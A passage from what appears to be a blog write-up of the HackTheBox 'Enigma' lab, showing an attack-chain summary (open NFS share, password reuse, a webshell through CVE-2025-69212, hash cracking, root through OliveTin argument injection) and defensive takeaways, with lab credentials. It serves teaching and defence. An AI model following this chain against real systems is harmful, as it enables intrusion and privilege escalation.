+<h2 id="The-Chain-Start-to-Finish"><a href="#The-Chain-Start-to-Finish" class="headerlink" title="The Chain, Start to Finish"></a>The Chain, Start to Finish</h2><div class="highlight-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">NFS export /srv/nfs/onboarding  (exported to *)</span><br><span class="line">  └─ onboarding PDF → kevin : Enigma2024!</span><br><span class="line">       └─ IMAPS as kevin → welcome email names sarah@enigma.htb</span><br><span class="line">            └─ password reuse → IMAPS as sarah → OpenSTAManager admin : Ne3s4rtars78s</span><br><span class="line">                 └─ CVE-2025-69212 P7M filename injection → webshell as www-data</span><br><span class="line">                      └─ config.inc.php → MySQL brollin : Fri3nds@9099</span><br><span class="line">                           └─ zz_users bcrypt → hashcat → haris : bestfriends</span><br><span class="line">                                └─ su haris through a PTY helper → user.txt</span><br><span class="line">                                     └─ OliveTin on 127.0.0.1:1337 (root, guest exec)</span><br><span class="line">                                          └─ db_pass argument injection → SUID bash → root.txt</span><br></pre></td></tr></table></figure></div>
+
+<h2 id="Key-Takeaways"><a href="#Key-Takeaways" class="headerlink" title="Key Takeaways"></a>Key Takeaways</h2><ul>
+<li><strong>An NFS export to <code>*</code> is a public file share.</strong> All it took to start the chain was an onboarding PDF with a plaintext password on it. Restrict exports to specific hosts, and never keep credentials in shared documents, especially ones titled “New Employee Access”.</li>
+<li><strong>One reused password turned one mailbox into two.</strong> <code>Enigma2024!</code> worked for both kevin and sarah, and that’s what got us from a regular employee to the admin panel. Default onboarding passwords have to be changed on first login, and that has to be enforced, not just written at the bottom of the PDF.</li>
+<li><strong>“Use the admin account for now” never stays temporary.</strong> Emailing shared admin credentials put the most powerful account in the app in a mailbox anyone with sarah’s password could read.</li>
+<li><strong>Patch the boring line-of-business apps too.</strong> CVE-2025-69212 gives any authenticated user code execution through a filename. Invoicing and helpdesk software rarely gets patched quickly, and that’s exactly where bugs like this stay around for years.</li>
+<li><strong>Password reuse goes across layers, not just across accounts.</strong> haris used the same password for the web app and the OS, so cracking a hash from the app’s database got us a shell on the system.</li>
+<li><strong>OliveTin was running as root, trusted guests, and put user input into a shell.</strong> Any one of those is bad, and together they’re instant root. If you template arguments into a <code>shell:</code> string, they have to be strictly typed or escaped, and an automation daemon should never run as root with guest execution enabled.</li>
+<li><strong>The loopback firewall rule was a nice touch.</strong> It forced the OliveTin call to go through haris specifically, a good reminder that <em>who</em> can reach a socket is part of the attack surface, not just whether it’s listening.</li>
+</ul>
+<p>That was it for Enigma, hope you learned something new!</p>
+<p>-0xkujen</p>
+
+        </div>
+
+        
+            <div class="post-copyright-info px-2 sm:px-6 md:px-8">
+                <div class="article-copyright-info-container">
+    <ul>
+        <li><strong>Title:</strong> Hackthebox: Enigma</li>
+        <li><strong>Author:</strong> Foued SAIDI</li>
+        <li><strong>Created at
+                :</strong> 2026-12-26 18:00:00</li>
+        
+            <li>
+                <strong>Updated at
+                    :</strong> 2026-12-26 16:21:55
+            </li>
+        
+        <li>
+            <strong>Link:</strong> https://kujen5.github.io/2026/12/26/Hackthebox-Enigma/
+        </li>
+        <li>
+            <strong>
+                License:
+            </strong>
+            
+
+            
+                This work is licensed under <a class="license" target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0">CC BY-NC-SA 4.0</a>.
+            
+        </li>
+    </ul>
+</div>
+
+            </div>
+        
+
+        
+            <ul class="post-tags-box">
+                
+                    <li class="tag-item">
+                        <a href="/tags/Linux/">#Linux</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/RCE/">#RCE</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/Webshell/">#Webshell</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/Linux-PE/">#Linux-PE</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/Command-Injection/">#Command Injection</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/Password-Reuse/">#Password Reuse</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/NFS/">#NFS</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/IMAP/">#IMAP</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/OpenSTAManager/">#OpenSTAManager</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/CVE-2025-69212/">#CVE-2025-69212</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/Hashcat/">#Hashcat</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/OliveTin/">#OliveTin</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/Argument-Injection/">#Argument Injection</a>&nbsp;
+                    </li>
+                
+                    <li class="tag-item">
+                        <a href="/tags/SUID/">#SUID</a>&nbsp;
+                    </li>
+                
+            </ul>
+        
+
+        
+
+        
+            <div class="article-nav my-8 flex justify-between items-center px-2 sm:px-6 md:px-8">
+                
+                
+                    <div class="article-next border-border-color shadow-redefine-flat shadow-shadow-color-2 rounded-medium px-4 py-2 hover:shadow-redefine-flat-hover hover:shadow-shadow-color-2">
+                        <a class="next"
+                        rel="next"
+                        href="/2026/12/19/Hackthebox-Connected/"
+                        >
+                            <span class="title flex justify-center items-center">
+                                <span class="post-nav-title-item">Hackthebox: Connected</span>
+                                <span class="post-nav-item">Next posts</span>
+                            </span>
+                            <span class="right arrow-icon flex justify-center items-center">
+                                <i class="fa-solid fa-chevron-right"></i>
+                            </span>
+                        </a>
+                    </div>
+                
+            </div>
+        
+
+
+        
+    </div>
+
+    
+        <div class="toc-content-container">
+            <div class="post-toc-wrap">
+    <div class="post-toc">
+        <div class="toc-title">On this page</div>
+        <div class="page-title">Hackthebox: Enigma</div>
+        <ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#Overview"><span class="nav-text">Overview</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Reconnaissance"><span class="nav-text">Reconnaissance</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#NFS-The-Onboarding-PDF"><span class="nav-text">NFS - The Onboarding PDF</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Mail-Hop-1-Kevin%E2%80%99s-Inbox"><span class="nav-text">Mail Hop #1 - Kevin’s Inbox</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Mail-Hop-2-Sarah-Reuses-the-Password"><span class="nav-text">Mail Hop #2 - Sarah Reuses the Password</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Foothold-CVE-2025-69212-OpenSTAManager-P7M-Command-Injection"><span class="nav-text">Foothold - CVE-2025-69212 (OpenSTAManager P7M Command Injection)</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#Fingerprinting-OpenSTAManager"><span class="nav-text">Fingerprinting OpenSTAManager</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#Finding-the-import-endpoint"><span class="nav-text">Finding the import endpoint</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#Building-the-malicious-ZIP"><span class="nav-text">Building the malicious ZIP</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Looting-the-App-DB-Creds-to-haris"><span class="nav-text">Looting the App - DB Creds to haris</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#User-Flag"><span class="nav-text">User Flag</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#SSH-says-no"><span class="nav-text">SSH says no</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#su-through-a-PTY-helper"><span class="nav-text">su through a PTY helper</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Privilege-Escalation-OliveTin-Guest-Exec-Argument-Injection"><span class="nav-text">Privilege Escalation - OliveTin Guest Exec + Argument Injection</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#A-root-service-on-loopback"><span class="nav-text">A root service on loopback</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#The-loopback-firewall"><span class="nav-text">The loopback firewall</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#Crafting-the-payload"><span class="nav-text">Crafting the payload</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Root-Flag"><span class="nav-text">Root Flag</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#The-Chain-Start-to-Finish"><span class="nav-text">The Chain, Start to Finish</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#Key-Takeaways"><span class="nav-text">Key Takeaways</span></a></li></ol>
+
+    </div>
+</div>
+        </div>
+    
+</div>
+
+
+
+                
+
+            </div>
+
+            
+
+        </div>
+
+        <div class="main-content-footer">
+            <footer class="footer mt-5 py-5 h-auto text-base text-third-text-color relative border-t-2 border-t-border-color">
+    <div class="info-container py-3 text-center">
+        
+        <div class="text-center">
+            &copy;
+            
+              <span>2023</span>
+              -
+            
+            2026&nbsp;&nbsp;<i class="fa-solid fa-heart fa-beat" style="--fa-animation-duration: 0.5s; color: #f54545"></i>&nbsp;&nbsp;<a href="/">Foued SAIDI</a>
+        </div>
+        
+            <script data-swup-reload-script src="https://busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script>
+            <div class="relative text-center lg:absolute lg:right-[20px] lg:top-1/2 lg:-translate-y-1/2 lg:text-right">
+                
+                    <span id="busuanzi_container_site_uv" class="lg:!block">
+                        <span class="text-sm">VISITOR COUNT</span>
+                        <span id="busuanzi_value_site_uv"></span>
+                    </span>
+                
+                
+                    <span id="busuanzi_container_site_pv" class="lg:!block">
+                        <span class="text-sm">TOTAL PAGE VIEWS</span>
+                        <span id="busuanzi_value_site_pv"></span>
+                    </span>
+                
+            </div>
+        
+        <div class="relative text-center lg:absolute lg:left-[20px] lg:top-1/2 lg:-translate-y-1/2 lg:text-left">
+            <span class="lg:block text-sm">POWERED BY <?xml version="1.0" encoding="utf-8"?><!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"><svg class="relative top-[2px] inline-block align-baseline" version="1.1" id="圖層_1" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" x="0px" y="0px" width="1rem" height="1rem" viewBox="0 0 512 512" enable-background="new 0 0 512 512" xml:space="preserve"><path fill="#0E83CD" d="M256.4,25.8l-200,115.5L56,371.5l199.6,114.7l200-115.5l0.4-230.2L256.4,25.8z M349,354.6l-18.4,10.7l-18.6-11V275H200v79.6l-18.4,10.7l-18.6-11v-197l18.5-10.6l18.5,10.8V237h112v-79.6l18.5-10.6l18.5,10.8V354.6z"/></svg><a target="_blank" class="text-base" href="https://hexo.io">Hexo</a></span>
+            <span class="text-sm lg:block">THEME&nbsp;<a class="text-base" target="_blank" href="https://github.com/EvanNotFound/hexo-theme-redefine">Redefine v2.5.2</a></span>
+        </div>
+        
+        
+            <div>
+                Blog up for <span class="odometer" id="runtime_days" ></span> days <span class="odometer" id="runtime_hours"></span> hrs <span class="odometer" id="runtime_minutes"></span> Min <span class="odometer" id="runtime_seconds"></span> Sec
+            </div>
+        
+        
+            <script data-swup-reload-script>
+                try {
+                    function odometer_init() {
+                    const elements = document.querySelectorAll('.odometer');
+                    elements.forEach(el => {
+                        new Odometer({
+                            el,
+                            format: '( ddd).dd',
+                            duration: 200
+                        });
+                    });
+                    }
+                    odometer_init();
+                } catch (error) {}
+            </script>
+        
+        
+        
+    </div>  
+</footer>
+        </div>
+    </div>
+
+    
+        <div class="post-tools">
+            <div class="post-tools-container">
+    <ul class="article-tools-list">
+        <!-- TOC aside toggle -->
+        
+            <li class="right-bottom-tools page-aside-toggle">
+                <i class="fa-regular fa-outdent"></i>
+            </li>
+        
+
+        <!-- go comment -->
+        
+    </ul>
+</div>
+
+        </div>
+    
+
+    <div class="right-side-tools-container">
+        <div class="side-tools-container">
+    <ul class="hidden-tools-list">
+        <li class="right-bottom-tools tool-font-adjust-plus flex justify-center items-center">
+            <i class="fa-regular fa-magnifying-glass-plus"></i>
+        </li>
+
+        <li class="right-bottom-tools tool-font-adjust-minus flex justify-center items-center">
+            <i class="fa-regular fa-magnifying-glass-minus"></i>
+        </li>
+
+        <li class="right-bottom-tools tool-dark-light-toggle flex justify-center items-center">
+            <i class="fa-regular fa-moon"></i>
+        </li>
+
+        <!-- rss -->
+        
+
+        
+
+        <li class="right-bottom-tools tool-scroll-to-bottom flex justify-center items-center">
+            <i class="fa-regular fa-arrow-down"></i>
+        </li>
+    </ul>
+
+    <ul class="visible-tools-list">
+        <li class="right-bottom-tools toggle-tools-list flex justify-center items-center">
+            <i class="fa-regular fa-cog fa-spin"></i>
+        </li>
+        
+            <li class="right-bottom-tools tool-scroll-to-top flex justify-center items-center">
+                <i class="arrow-up fas fa-arrow-up"></i>
+                <span class="percent"></span>
+            </li>
+        
+        
+    </ul>
+</div>
+
+    </div>
+
+    <div class="image-viewer-container">
+    <img src="">
+</div>
+
+
+    
+
+</main>
+
+
+    
+<script src="/js/libs/Swup.min.js"></script>
+
+<script src="/js/libs/SwupSlideTheme.min.js"></script>
+
+<script src="/js/libs/SwupScriptsPlugin.min.js"></script>
+
+<script src="/js/libs/SwupProgressPlugin.min.js"></script>
+
+<script src="/js/libs/SwupScrollPlugin.min.js"></script>
+
+<script src="/js/libs/SwupPreloadPlugin.min.js"></script>
+
+<script>
+    const swup = new Swup({
+        plugins: [
+            new SwupScriptsPlugin({
+                optin: true,
+            }),
+            new SwupProgressPlugin(),
+            new SwupScrollPlugin({
+                offset: 80,
+            }),
+            new SwupSlideTheme({
+                mainElement: ".main-content-body",
+            }),
+            new SwupPreloadPlugin(),
+        ],
+        containers: ["#swup"],
+    });
+</script>
+
+
+
+
+
+
+
+<script src="/js/tools/imageViewer.js" type="module"></script>
+
+<script src="/js/utils.js" type="module"></script>
+
+<script src="/js/main.js" type="module"></script>
+
+<script src="/js/layouts/navbarShrink.js" type="module"></script>
+
+<script src="/js/tools/scrollTopBottom.js" type="module"></script>
+
+<script src="/js/tools/lightDarkSwitch.js" type="module"></script>
+
+<script src="/js/layouts/categoryList.js" type="module"></script>
+
+
+
+
+
+    
+<script src="/js/tools/codeBlock.js" type="module"></script>
+
+
+
+
+    
+<script src="/js/layouts/lazyload.js" type="module"></script>
+
+
+
+
+    
+<script src="/js/tools/runtime.js"></script>
+
+    
+<script src="/js/libs/odometer.min.js"></script>
+
+    
+<link rel="stylesheet" href="/assets/odometer-theme-minimal.css">
+
+
+
+
+  
+<script src="/js/libs/Typed.min.js"></script>
+
+  
+<script src="/js/plugins/typed.js" type="module"></script>
+
+
+
+
+
+
+
+<div class="post-scripts" data-swup-reload-script>
+    
+        
+<script src="/js/libs/anime.min.js"></script>
+
+        
+<script src="/js/tools/tocToggle.js" type="module"></script>
+
+<script src="/js/layouts/toc.js" type="module"></script>
+
+<script src="/js/plugins/tabs.js" type="module"></script>
+
+    
+</div>
+
+
+</body>
+</html>
